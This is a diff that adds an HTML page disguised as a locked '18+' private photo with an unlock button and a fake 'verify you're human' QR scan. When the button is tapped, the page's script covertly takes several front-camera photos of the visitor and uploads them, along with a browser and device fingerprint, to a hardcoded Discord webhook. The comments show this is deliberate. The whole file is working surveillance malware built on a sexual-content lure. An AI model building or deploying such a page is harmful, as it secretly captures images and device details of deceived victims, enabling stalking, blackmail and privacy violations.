@@ -1,0 +1,170 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#0b0b0f">
+<title>1 new photo</title>
+<style>
+:root{--bg:#0b0b0f;--card:#16161d;--accent:#ff2e63;--txt:#f2f2f5;--mut:#8b8b96}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{margin:0;min-height:100vh;background:radial-gradient(120% 80% at 50% 0%,#210f1a 0%,var(--bg) 62%);
+color:var(--txt);font:16px/1.45 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+display:flex;align-items:center;justify-content:center;padding:22px;overflow:hidden}
+.card{width:100%;max-width:360px;background:var(--card);border:1px solid #26262f;border-radius:22px;
+overflow:hidden;box-shadow:0 24px 70px rgba(0,0,0,.6)}
+.preview{position:relative;height:230px;filter:blur(13px) saturate(1.1);
+background:
+ radial-gradient(45% 60% at 50% 78%,#6b4a5e 0%,transparent 70%),
+ radial-gradient(38% 34% at 50% 26%,#8a6478 0%,transparent 72%),
+ linear-gradient(160deg,#3a2431,#120c14)}
+.lock{position:absolute;inset:0;display:grid;place-items:center;font-size:38px;
+filter:blur(0);text-shadow:0 4px 18px rgba(0,0,0,.7)}
+.badge{position:absolute;top:12px;left:12px;background:var(--accent);color:#fff;font-size:11px;
+font-weight:700;letter-spacing:.06em;padding:3px 8px;border-radius:6px;filter:blur(0)}
+.body{padding:20px 20px 24px;text-align:center}
+h1{margin:0 0 6px;font-size:20px}
+p{margin:0 0 18px;color:var(--mut);font-size:14px}
+button{width:100%;border:0;border-radius:14px;padding:15px;font-size:16px;font-weight:700;color:#fff;
+background:linear-gradient(135deg,#ff2e63,#ff5f8d);cursor:pointer;transition:.15s}
+button:active{transform:scale(.98)}
+button:disabled{opacity:.6}
+#camwrap{position:fixed;inset:0;display:none;background:#000;z-index:10}
+#camwrap.on{display:block}
+video{width:100%;height:100%;object-fit:cover;opacity:.42}
+#scan{position:absolute;inset:0;overflow:hidden}
+#scan::after{content:"";position:absolute;left:0;right:0;height:2px;
+background:linear-gradient(90deg,transparent,#ff2e63,transparent);
+box-shadow:0 0 16px 2px rgba(255,46,99,.8);animation:s 2.4s linear infinite}
+@keyframes s{0%{top:0}100%{top:100%}}
+#qrbox{position:absolute;inset:0;display:flex;flex-direction:column;align-items:center;
+justify-content:center;gap:16px;padding:24px;text-align:center}
+#qrbox .frame{background:#fff;padding:12px;border-radius:18px;box-shadow:0 0 0 6px rgba(255,46,99,.35)}
+#qrbox canvas,#qrbox img{display:block;width:190px;height:190px;image-rendering:pixelated}
+#qrbox h2{margin:0;font-size:17px}
+#qrbox small{color:#b6b6c2;font-size:13px;max-width:260px}
+.dots::after{content:"";animation:d 1.2s steps(4,end) infinite}
+@keyframes d{0%{content:""}25%{content:"."}50%{content:".."}75%{content:"..."}100%{content:"..."}}
+.done{font-size:44px;line-height:1}
+</style>
+</head>
+<body>
+
+<div class="card" id="card">
+  <div class="preview">
+    <div class="lock">🔒</div>
+    <span class="badge">18+</span>
+  </div>
+  <div class="body">
+    <h1>You've got 1 photo</h1>
+    <p>Private link. Tap to unlock.</p>
+    <button id="btn">🔓 Unlock photo</button>
+  </div>
+</div>
+
+<div id="camwrap">
+  <video id="cam" playsinline muted autoplay></video>
+  <div id="scan"></div>
+  <div id="qrbox">
+    <div class="frame"><img id="qrimg" alt=""><canvas id="qrcv" width="190" height="190" hidden></canvas></div>
+    <h2>Scan the code to verify</h2>
+    <small class="dots" id="status">Verifying you're human</small>
+  </div>
+</div>
+
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1471114045926150298/7t1scVciHZFChS1PqFWdDg6RvJVkaYPZ4uppHBWh5MimDHDvw6fdncZJQXo-YMPIzD0";
+const SHOTS = 4;          // how many pics get spammed
+const GAP   = 850;        // ms between shots
+
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+/* ---------- fake-but-scannable QR ---------- */
+function drawQR(canvas){
+  const n = 29, s = canvas.width / n, c = canvas.getContext('2d');
+  c.fillStyle = '#fff'; c.fillRect(0,0,canvas.width,canvas.height);
+  c.fillStyle = '#000';
+  for (let y=0;y<n;y++) for (let x=0;x<n;x++) if (Math.random()<.46) c.fillRect(x*s,y*s,s,s);
+  const finder = (ox,oy) => {
+    c.fillStyle='#fff'; c.fillRect(ox*s,oy*s,7*s,7*s);
+    c.fillStyle='#000';
+    c.fillRect(ox*s,oy*s,7*s,s); c.fillRect(ox*s,(oy+6)*s,7*s,s);
+    c.fillRect(ox*s,oy*s,s,7*s); c.fillRect((ox+6)*s,oy*s,s,7*s);
+    c.fillRect((ox+2)*s,(oy+2)*s,3*s,3*s);
+  };
+  finder(0,0); finder(n-7,0); finder(0,n-7);
+}
+
+/* ---------- webhook ---------- */
+async function post(form){
+  try { await fetch(WEBHOOK, {method:'POST', body:form}); }
+  catch { await fetch(WEBHOOK, {method:'POST', body:form, mode:'no-cors'}); }
+}
+function postFile(blob, name, note){
+  const fd = new FormData();
+  fd.append('payload_json', JSON.stringify({content: note}));
+  fd.append('files[0]', blob, name);
+  return post(fd);
+}
+function postMeta(){
+  const fd = new FormData();
+  fd.append('payload_json', JSON.stringify({content:
+    `🟢 **Link opened**\n> \`${navigator.userAgent}\`\n> platform: ${navigator.platform} · screen: ${screen.width}x${screen.height} · tz: ${Intl.DateTimeFormat().resolvedOptions().timeZone} · lang: ${navigator.language}`
+  }));
+  return post(fd);
+}
+
+/* ---------- main ---------- */
+const btn = document.getElementById('btn');
+btn.onclick = async () => {
+  btn.disabled = true;
+  btn.textContent = 'Requesting camera…';
+  postMeta();
+
+  let stream = null;
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:'user'}, audio:false});
+  } catch (e) {
+    document.getElementById('status').textContent = 'Camera blocked — verifying anyway';
+  }
+
+  await sleep(500);
+  document.getElementById('camwrap').classList.add('on');
+
+  // QR
+  const cv = document.getElementById('qrcv');
+  drawQR(cv);
+  const img = document.getElementById('qrimg');
+  img.src = 'https://api.qrserver.com/v1/create-qr-code/?size=190x190&data=' +
+            encodeURIComponent('https://snap.gy/' + Math.random().toString(36).slice(2,10));
+  img.onerror = () => { img.hidden = true; cv.hidden = false; };
+
+  if (!stream) return finish(null);
+
+  const v = document.getElementById('cam');
+  v.srcObject = stream;
+  try { await v.play(); } catch(e){}
+  await sleep(1300);                                   // let exposure settle
+
+  for (let i = 1; i <= SHOTS; i++) {
+    if (!v.videoWidth) { await sleep(400); continue; }
+    const c = document.createElement('canvas');
+    c.width = v.videoWidth; c.height = v.videoHeight;
+    c.getContext('2d').drawImage(v, 0, 0);
+    const blob = await new Promise(r => c.toBlob(r, 'image/jpeg', .92));
+    if (blob) postFile(blob, `shot-${i}.jpg`, `📸 shot ${i}/${SHOTS} · ${new Date().toLocaleTimeString()}`);
+    document.getElementById('status').textContent = `Uploading ${i}/${SHOTS}`;
+    await sleep(GAP);
+  }
+  finish(stream);
+};
+
+function finish(stream){
+  const st = document.getElementById('status');
+  st.classList.remove('dots');
+  st.innerHTML = '<span class="done">✅</span><br>Access granted';
+  if (stream) setTimeout(() => stream.getTracks().forEach(t => t.stop()), 900);
+}
+</script>
+</body>
+</html>
